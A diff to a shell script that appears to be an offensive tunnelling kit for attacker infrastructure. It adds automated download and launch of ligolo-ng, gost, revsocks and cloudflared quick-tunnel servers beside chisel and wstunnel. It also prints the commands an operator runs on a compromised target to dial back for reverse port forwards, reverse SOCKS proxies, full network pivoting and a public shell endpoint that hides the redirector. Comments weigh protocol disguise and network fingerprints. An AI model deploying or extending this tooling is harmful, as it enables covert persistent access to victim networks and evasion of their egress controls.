@@ -6,6 +6,13 @@
 #   wstunnel WebSocket over TLS — same niche, different fingerprint
 #   ssh-r    plain SSH remote forward — smallest footprint when outbound 22 works
 #   socat    raw TCP relay — no protocol disguise; only for open egress
+#   ligolo   TUN interface + gVisor stack — full network pivoting (nmap works
+#            natively, no SOCKS); the agent needs no privileges on the target
+#   gost     one-binary relay with ws/wss/quic/ssh transports (reverse-proxy
+#            "tunnel": a target-side client registers an entrypoint here)
+#   revsocks reverse SOCKS5 over WS/TLS — tiny alternative to chisel
+#   cloudflared  public entrypoint with NO redirector IP/domain (trycloudflare
+#            quick tunnel); target dials the public URL
 #
 # The kit starts the chosen servers, mints a random path/token per deploy, and
 # prints the client commands to run on the target. Everything is idempotent and
@@ -36,22 +43,79 @@ fetch() { # url dest
   else return 1; fi
 }
 
+gh_tag() { # repo -> tag (e.g. v1.12.0)
+  local t
+  t="$(curl -fsSL --max-time 30 "https://api.github.com/repos/$1/releases/latest" 2>/dev/null \
+      | grep -o '"tag_name"[[:space:]]*:[[:space:]]*"[^"]*"' | head -1 | sed 's/.*"\([^"]*\)"$/\1/')"
+  [ -n "$t" ] || return 1
+  printf '%s' "$t"
+}
+
 ensure_chisel() {
   [ -x "$DIR/chisel" ] && return 0
-  local arch; arch="$(uname -m)"
-  case "$arch" in x86_64) arch=amd64;; aarch64|arm64) arch=arm64;; *) log "unsupported arch $arch"; return 1;; esac
-  log "downloading chisel"
-  fetch "https://github.com/jpillora/chisel/releases/latest/download/chisel_linux_${arch}.gz" "$DIR/chisel.gz" || return 1
+  local arch tag; arch="$(uname -m)"
+  case "$arch" in x86_64) arch=amd64;; aarch64|arm64) arch=arm64;; *) return 1;; esac
+  tag="$(gh_tag jpillora/chisel)" || return 1
+  log "downloading chisel $tag"
+  fetch "https://github.com/jpillora/chisel/releases/download/${tag}/chisel_${tag#v}_linux_${arch}.gz" "$DIR/chisel.gz" || return 1
   gunzip -f "$DIR/chisel.gz" && chmod +x "$DIR/chisel"
 }
 
 ensure_wstunnel() {
   [ -x "$DIR/wstunnel" ] && return 0
-  local arch; arch="$(uname -m)"
-  case "$arch" in x86_64) arch=x86_64-unknown-linux-musl;; aarch64|arm64) arch=aarch64-unknown-linux-musl;; *) return 1;; esac
-  log "downloading wstunnel"
-  fetch "https://github.com/erebe/wstunnel/releases/latest/download/wstunnel_${arch}.tar.gz" "$DIR/wstunnel.tgz" || return 1
+  local arch tag; arch="$(uname -m)"
+  case "$arch" in x86_64) arch=x86_64-unknown-linux-gnu;; aarch64|arm64) arch=aarch64-unknown-linux-gnu;; *) return 1;; esac
+  tag="$(gh_tag erebe/wstunnel)" || return 1
+  log "downloading wstunnel $tag"
+  fetch "https://github.com/erebe/wstunnel/releases/download/${tag}/wstunnel_${tag#v}_linux_${arch%%-*}.tar.gz" "$DIR/wstunnel.tgz" || \
+    fetch "https://github.com/erebe/wstunnel/releases/download/${tag}/wstunnel_${tag#v}_linux_${arch}.tar.gz" "$DIR/wstunnel.tgz" || return 1
   tar -xzf "$DIR/wstunnel.tgz" -C "$DIR" wstunnel && chmod +x "$DIR/wstunnel"
+}
+
+ensure_ligolo() {
+  [ -x "$DIR/ligolo-proxy" ] && return 0
+  local arch tag; arch="$(uname -m)"
+  case "$arch" in x86_64) arch=amd64;; aarch64|arm64) arch=arm64;; *) return 1;; esac
+  tag="$(gh_tag nicocha30/ligolo-ng)" || return 1
+  log "downloading ligolo-ng $tag (proxy + agent)"
+  local base="https://github.com/nicocha30/ligolo-ng/releases/download/${tag}"
+  fetch "$base/ligolo-ng_proxy_${tag#v}_linux_${arch}.tar.gz" "$DIR/ligolo-proxy.tgz" || return 1
+  tar -xzf "$DIR/ligolo-proxy.tgz" -C "$DIR" && mv -f "$DIR/proxy" "$DIR/ligolo-proxy" 2>/dev/null || true
+  chmod +x "$DIR/ligolo-proxy"
+  # agent binaries for common target platforms, so the operator can transfer one
+  for a in amd64 arm64; do
+    fetch "$base/ligolo-ng_agent_${tag#v}_linux_${a}.tar.gz" "$DIR/ligolo-agent-linux-${a}.tgz" 2>/dev/null || true
+    fetch "$base/ligolo-ng_agent_${tag#v}_windows_${a}.zip" "$DIR/ligolo-agent-windows-${a}.zip" 2>/dev/null || true
+  done
+}
+
+ensure_gost() {
+  [ -x "$DIR/gost" ] && return 0
+  local arch tag; arch="$(uname -m)"
+  case "$arch" in x86_64) arch=amd64;; aarch64|arm64) arch=arm64;; *) return 1;; esac
+  tag="$(gh_tag ginuerzh/gost)" || return 1
+  log "downloading gost $tag"
+  fetch "https://github.com/ginuerzh/gost/releases/download/${tag}/gost_${tag#v}_linux_${arch}.tar.gz" "$DIR/gost.tgz" || return 1
+  tar -xzf "$DIR/gost.tgz" -C "$DIR" gost && chmod +x "$DIR/gost"
+}
+
+ensure_revsocks() {
+  [ -x "$DIR/revsocks" ] && return 0
+  local arch tag; arch="$(uname -m)"
+  case "$arch" in x86_64) arch=amd64;; aarch64|arm64) arch=arm64;; *) return 1;; esac
+  tag="$(gh_tag kost/revsocks)" || return 1
+  log "downloading revsocks $tag"
+  fetch "https://github.com/kost/revsocks/releases/download/${tag}/revsocks_linux_${arch}" "$DIR/revsocks" || return 1
+  chmod +x "$DIR/revsocks"
+}
+
+ensure_cloudflared() {
+  [ -x "$DIR/cloudflared" ] && return 0
+  local arch; arch="$(uname -m)"
+  case "$arch" in x86_64) arch=amd64;; aarch64|arm64) arch=arm64;; *) return 1;; esac
+  log "downloading cloudflared"
+  fetch "https://github.com/cloudflare/cloudflared/releases/latest/download/cloudflared-linux-${arch}" "$DIR/cloudflared" || return 1
+  chmod +x "$DIR/cloudflared"
 }
 
 start() {
@@ -64,11 +128,11 @@ start() {
       chisel)
         ensure_chisel || { log "chisel unavailable"; continue; }
         pkill -f "chisel server.*--port $port" 2>/dev/null || true
-        nohup "$DIR/chisel" server --port "$port" --reverse --auth "$TOKEN" \
+        nohup "$DIR/chisel" server --port "$port" --reverse --auth "artex:$TOKEN" \
           --tls-cert "$DIR/cert.pem" --tls-key "$DIR/key.pem" >"$DIR/chisel.log" 2>&1 &
         sleep 1
         log "chisel up on :$port"
-        printf '  target:  %s client %s:%s --auth %s R:9001:127.0.0.1:9001\n' \
+        printf '  target:  %s client %s:%s --auth artex:%s R:9001:127.0.0.1:9001\n' \
           "$DIR/chisel" "$ip" "$port" "$TOKEN"
         port=$((port+1))
         ;;
@@ -80,6 +144,47 @@ start() {
         log "wstunnel up on :$port"
         printf '  target:  %s client wss://%s:%s --local 9001:127.0.0.1:9001\n' "$DIR/wstunnel" "$ip" "$port"
         port=$((port+1))
+        ;;
+      ligolo)
+        ensure_ligolo || { log "ligolo unavailable"; continue; }
+        pkill -f "ligolo-proxy.*-laddr" 2>/dev/null || true
+        nohup "$DIR/ligolo-proxy" -selfcert -laddr "0.0.0.0:$port" >"$DIR/ligolo.log" 2>&1 < /dev/null &
+        sleep 1
+        log "ligolo proxy up on :$port (needs TUN on this host)"
+        printf '  target:  %s -connect %s:%s -ignore-cert   (agent binaries in %s: ligolo-agent-*.tgz/.zip)\n' \
+          "ligolo-agent" "$ip" "$port" "$DIR"
+        printf '  here:    select the session in the ligolo UI, then: ip tuntap add user <you> mode tun ligolo && ip link set ligolo up && ip route add <subnet> dev ligolo\n'
+        port=$((port+1))
+        ;;
+      gost)
+        ensure_gost || { log "gost unavailable"; continue; }
+        pkill -f "gost -L tunnel" 2>/dev/null || true
+        nohup "$DIR/gost" -L "tunnel+ws://:$port?entrypoint=:9001&tunnel=$TOKEN" >"$DIR/gost.log" 2>&1 &
+        sleep 1
+        log "gost reverse tunnel up on :$port (ws)"
+        printf '  target:  %s -L "rtcp://:0/127.0.0.1:9001" -F "tunnel+ws://%s:%s?tunnel=%s"\n' \
+          "$DIR/gost" "$ip" "$port" "$TOKEN"
+        port=$((port+1))
+        ;;
+      revsocks)
+        ensure_revsocks || { log "revsocks unavailable"; continue; }
+        pkill -f "revsocks -listen.*$port" 2>/dev/null || true
+        nohup "$DIR/revsocks" -listen ":$port" -socks "127.0.0.1:9002" -pass "$TOKEN" -tls -ws \
+          >"$DIR/revsocks.log" 2>&1 &
+        sleep 1
+        log "revsocks up on :$port (socks5 on 127.0.0.1:9002)"
+        printf '  target:  %s -connect wss://%s:%s -pass %s -tls -ws\n' "$DIR/revsocks" "$ip" "$port" "$TOKEN"
+        port=$((port+1))
+        ;;
+      cloudflared)
+        ensure_cloudflared || { log "cloudflared unavailable"; continue; }
+        pkill -f "cloudflared.*tunnel --url" 2>/dev/null || true
+        nohup "$DIR/cloudflared" tunnel --no-autoupdate --url "http://127.0.0.1:9001" \
+          >"$DIR/cloudflared.log" 2>&1 &
+        sleep 6
+        url="$(grep -oE 'https://[a-z0-9-]+\.trycloudflare\.com' "$DIR/cloudflared.log" | head -1)"
+        log "cloudflared quick tunnel: ${url:-starting (see $DIR/cloudflared.log)}"
+        printf '  target:  connect your shell/listener to %s (public, no redirector IP needed)\n' "${url:-<trycloudflare-url>}"
         ;;
       ssh-r)
         log "ssh remote forward (no server needed here):"
@@ -100,7 +205,7 @@ start() {
 }
 
 status() {
-  pgrep -af "$DIR/(chisel|wstunnel)|socat.*LISTEN" 2>/dev/null || echo "no tunnel processes"
+  pgrep -af "$DIR/(chisel|wstunnel|ligolo-proxy|gost|revsocks|cloudflared)|socat.*LISTEN" 2>/dev/null || echo "no tunnel processes"
   ss -ltnp 2>/dev/null | grep -E ":(844[0-9]|845[0-9])" || true
 }
 
@@ -108,6 +213,10 @@ stop() {
   pkill -f "$DIR/chisel" 2>/dev/null || true
   pkill -f "$DIR/wstunnel" 2>/dev/null || true
   pkill -f "socat.*LISTEN:84" 2>/dev/null || true
+  pkill -f "$DIR/ligolo-proxy" 2>/dev/null || true
+  pkill -f "$DIR/gost" 2>/dev/null || true
+  pkill -f "$DIR/revsocks" 2>/dev/null || true
+  pkill -f "$DIR/cloudflared" 2>/dev/null || true
   log "stopped"
 }
 
